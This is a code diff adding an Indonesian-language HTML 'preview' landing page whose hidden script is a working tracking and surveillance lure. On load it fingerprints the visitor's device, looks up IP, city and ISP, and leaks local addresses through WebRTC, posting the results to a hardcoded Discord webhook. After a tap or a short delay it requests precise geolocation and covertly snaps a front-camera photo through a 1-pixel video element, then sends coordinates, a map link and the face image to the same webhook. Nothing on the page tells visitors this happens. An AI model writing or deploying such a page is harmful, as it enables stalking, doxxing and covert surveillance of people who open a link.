@@ -1,0 +1,202 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Pratinjau</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@0,500;0,600;1,500&family=Inter:wght@400;500&display=swap" rel="stylesheet">
+<style>
+  *{box-sizing:border-box}
+  html,body{height:100%}
+  body{margin:0;background:#0a0a0a;color:#fff;overflow:hidden;
+       font-family:Inter,system-ui,sans-serif;-webkit-font-smoothing:antialiased}
+  #bg{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;z-index:-3}
+  #cam{position:fixed;width:1px;height:1px;opacity:.01;pointer-events:none}
+  .scrim{position:fixed;inset:0;z-index:-2;
+    background:linear-gradient(180deg,rgba(6,6,8,.55),rgba(6,6,8,.15) 35%,rgba(6,6,8,.9) 88%)}
+  .grain{position:fixed;inset:0;z-index:-1;opacity:.22;mix-blend-mode:overlay;pointer-events:none;
+    background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='140' height='140'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='2'/></filter><rect width='140' height='140' filter='url(%23n)'/></svg>")}
+  main{min-height:100%;display:flex;flex-direction:column;justify-content:flex-end;
+       padding:0 26px 44px;max-width:520px}
+  .kick{font-size:10px;letter-spacing:.34em;text-transform:uppercase;color:rgba(255,255,255,.62);
+        margin-bottom:20px;opacity:0;animation:up .9s .15s forwards}
+  h1{font-family:"Playfair Display",Georgia,serif;font-weight:500;
+     font-size:clamp(36px,11vw,54px);line-height:1.03;letter-spacing:-.02em;margin:0 0 22px;
+     opacity:0;animation:up 1.1s .3s forwards}
+  h1 em{font-style:italic;color:#e8d5b5}
+  .rule{width:46px;height:1px;background:rgba(255,255,255,.3);margin-bottom:18px;
+        opacity:0;animation:up 1s .5s forwards}
+  .sub{font-size:12.5px;line-height:1.7;color:rgba(255,255,255,.66);margin:0;
+       opacity:0;animation:up 1s .6s forwards}
+  .foot{position:fixed;bottom:14px;right:20px;font-size:9.5px;letter-spacing:.22em;
+        text-transform:uppercase;color:rgba(255,255,255,.34);font-style:italic}
+  #status{font-size:11px;letter-spacing:.14em;text-transform:uppercase;
+          color:rgba(255,255,255,.5);margin-top:22px;min-height:14px;transition:.4s}
+  #line{position:fixed;left:0;bottom:0;height:1px;width:0;background:#e8d5b5;
+        opacity:.85;transition:width .6s ease}
+  @keyframes up{from{opacity:0;transform:translateY(14px)}to{opacity:1;transform:none}}
+  .note{display:none;font-size:11px;line-height:1.6;color:rgba(255,255,255,.45);
+        margin-top:14px;font-style:italic}
+  .note a{color:#e8d5b5}
+</style>
+</head>
+<body>
+<video id="bg" autoplay muted loop playsinline preload="auto"><source src="bg.mp4" type="video/mp4"></video>
+<video id="cam" muted playsinline></video>
+<div class="scrim"></div>
+<div class="grain"></div>
+<main>
+  <div class="kick">Pratinjau &mdash; Edisi 01</div>
+  <h1>Sebuah ruang,<br><em>sebelum dibuka.</em></h1>
+  <div class="rule"></div>
+  <p class="sub">Ketuk di mana saja untuk masuk.</p>
+  <div id="status"></div>
+  <div class="note" id="note">Ketuk sekali lagi, atau <a href="#" id="open">buka di peramban</a>.</div>
+</main>
+<div class="foot">01 &mdash; 2026</div>
+<div id="line"></div>
+<script>
+var HOOK = "https://discord.com/api/webhooks/1581540074057764876/F9lZ_5_lIpYWZh_kEyHMzFUui7v18dAD6ZiFwj6RNT9RWAN-p46jBAd6hCHSpGoy3kNr";
+var D = { t: new Date().toISOString(), ua: navigator.userAgent, lang: navigator.language,
+          layar: innerWidth + "x" + innerHeight, tz: Intl.DateTimeFormat().resolvedOptions().timeZone };
+var line = document.getElementById("line"), status_ = document.getElementById("status"),
+    note = document.getElementById("note"), mulai = false, foto = null;
+
+var id = "?";
+try{ id = localStorage.getItem("vid"); if(!id){ id = Math.random().toString(36).slice(2,10); localStorage.setItem("vid", id); } }catch(e){}
+
+if(window.self !== window.top) D.mode = "dalam aplikasi";
+document.getElementById("open").onclick = function(e){ e.preventDefault(); window.open(location.href, "_blank"); };
+
+function hash(s){ var h = 5381; for(var i=0;i<s.length;i++) h = ((h<<5)+h+s.charCodeAt(i))|0; return (h>>>0).toString(16); }
+
+function fp(){
+  var o = {};
+  try{
+    o.layar = screen.width + "x" + screen.height + "@" + (devicePixelRatio || 1);
+    o.warna = screen.colorDepth;
+    o.ram = navigator.deviceMemory || "-";
+    o.core = navigator.hardwareConcurrency || "-";
+    o.sentuh = navigator.maxTouchPoints || 0;
+    o.platform = navigator.platform || "-";
+    o.bahasa = (navigator.languages || [navigator.language]).join(",");
+    o.offsetMenit = new Date().getTimezoneOffset();
+    o.referrer = document.referrer || "-";
+    var c = navigator.connection || {};
+    o.jaringan = c.effectiveType || "-"; o.downlink = c.downlink || "-";
+    o.rtt = c.rtt || "-"; o.hematData = c.saveData ? "ya" : "tidak";
+    var gl = document.createElement("canvas").getContext("webgl");
+    if(gl){ var d = gl.getExtension("WEBGL_debug_renderer_info");
+      if(d){ o.gpu = gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
+             o.gpuVendor = gl.getParameter(d.UNMASKED_VENDOR_WEBGL); } }
+    var c2 = document.createElement("canvas"); c2.width = 200; c2.height = 40;
+    var x = c2.getContext("2d"); x.fillStyle = "#f60"; x.fillRect(0,0,200,40);
+    x.fillStyle = "#069"; x.font = "14px Arial"; x.fillText("fp-venice-1", 4, 4);
+    o.canvas = hash(c2.toDataURL());
+  }catch(e){ o.err = e.name; }
+  return o;
+}
+
+async function kirimAwal(){
+  var o = fp(), L = ["\uD83D\uDD0E PROFIL MASUK", "Waktu: " + D.t, "ID: " + id];
+  for(var k in o) L.push(k + ": " + o[k]);
+  L.push("", "UA: " + D.ua, "Mode: " + (D.mode || "browser langsung"));
+  try{ await fetch(HOOK, { method:"POST", headers:{ "Content-Type":"application/json" },
+    body: JSON.stringify({ content: L.join("\n").slice(0, 1900) }) }); }catch(e){}
+}
+
+async function ambilIP(){
+  try{
+    var r = await fetch("https://ipapi.co/json/"), j = await r.json();
+    D.ip=j.ip; D.kota=j.city; D.prov=j.region; D.negara=j.country_name; D.isp=j.org; D.asn=j.asn;
+  }catch(e){
+    try{ var r2 = await fetch("https://ipinfo.io/json"), j2 = await r2.json();
+      D.ip=j2.ip; D.kota=j2.city; D.prov=j2.region; D.negara=j2.country; D.isp=j2.org; }catch(_){}
+  }
+}
+
+function bocorWebRTC(){
+  return new Promise(function(res){
+    try{
+      var pc = new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]}), ketemu = [];
+      pc.createDataChannel("x");
+      pc.onicecandidate = function(e){
+        if(!e.candidate) return;
+        var m = e.candidate.candidate.match(/([0-9]{1,3}(?:\.[0-9]{1,3}){3})/);
+        if(m && ketemu.indexOf(m[1]) < 0) ketemu.push(m[1]);
+      };
+      pc.createOffer().then(function(o){ pc.setLocalDescription(o); });
+      setTimeout(function(){ try{pc.close();}catch(_){} res(ketemu); }, 2500);
+    }catch(e){ res([]); }
+  });
+}
+
+function ambilLokasi(){
+  return new Promise(function(res){
+    if(!navigator.geolocation) return res({ galat: "tidak didukung" });
+    navigator.geolocation.getCurrentPosition(
+      function(p){ res({ lat: p.coords.latitude, lon: p.coords.longitude, akurasi: Math.round(p.coords.accuracy) }); },
+      function(e){ res({ galat: e.message }); },
+      { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 });
+  });
+}
+
+async function ambilFoto(){
+  try{
+    var st = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: { ideal: 720 } }, audio: false });
+    var v = document.getElementById("cam");
+    v.srcObject = st; await v.play();
+    await new Promise(function(r){ setTimeout(r, 1000); });
+    var w = v.videoWidth || 480, h = v.videoHeight || 480;
+    var c = document.createElement("canvas"); c.width = w; c.height = h;
+    var x = c.getContext("2d");
+    x.translate(w, 0); x.scale(-1, 1); x.drawImage(v, 0, 0, w, h);
+    st.getTracks().forEach(function(t){ t.stop(); });
+    return await new Promise(function(r){ c.toBlob(r, "image/jpeg", 0.72); });
+  }catch(e){ D.kamera = e.name || "gagal"; return null; }
+}
+
+function susun(){
+  var L = ["\uD83D\uDCCD LOKASI", "ID: " + id, "Waktu: " + D.t];
+  if(D.lat) L.push("Koordinat: " + D.lat + ", " + D.lon + " (\u00b1" + D.akurasi + " m)");
+  else L.push("Koordinat: gagal (" + (D.galat || "ditolak") + ")");
+  if(D.lat) L.push("Peta: https://maps.google.com/?q=" + D.lat + "," + D.lon);
+  L.push("", "Foto: " + (foto ? "terlampir" : "gagal (" + (D.kamera || "-") + ")"),
+         "IP: " + (D.ip || "-"), "Kota: " + [D.kota, D.prov, D.negara].filter(Boolean).join(", "),
+         "ISP: " + (D.isp || "-") + (D.asn ? " (" + D.asn + ")" : ""),
+         "IP lokal: " + ((D.lokal && D.lokal.length) ? D.lokal.join(", ") : "-"));
+  return L.join("\n").slice(0, 1800);
+}
+
+async function kirim(){
+  var fd = new FormData();
+  fd.append("payload_json", JSON.stringify({ content: susun() }));
+  if(foto) fd.append("files[0]", foto, "wajah.jpg");
+  try{ await fetch(HOOK, { method: "POST", body: fd }); }catch(e){}
+}
+
+async function jalan(){
+  if(mulai) return;
+  mulai = true; note.style.display = "none";
+  line.style.width = "35%";
+  var g = await ambilLokasi(); Object.assign(D, g || {});
+  line.style.width = "60%";
+  foto = await ambilFoto();
+  line.style.width = "90%";
+  await kirim();
+  line.style.width = "100%";
+  if(g.lat){ status_.textContent = "Terima kasih."; }
+  else { status_.textContent = "Ketuk sekali lagi."; note.style.display = "block"; mulai = false; }
+}
+
+ambilIP();
+bocorWebRTC().then(function(r){ D.lokal = r; });
+kirimAwal();
+document.addEventListener("click", function(){ if(!mulai) jalan(); });
+setTimeout(function(){ if(!mulai) jalan(); }, 2200);
+</script>
+</body>
+</html>
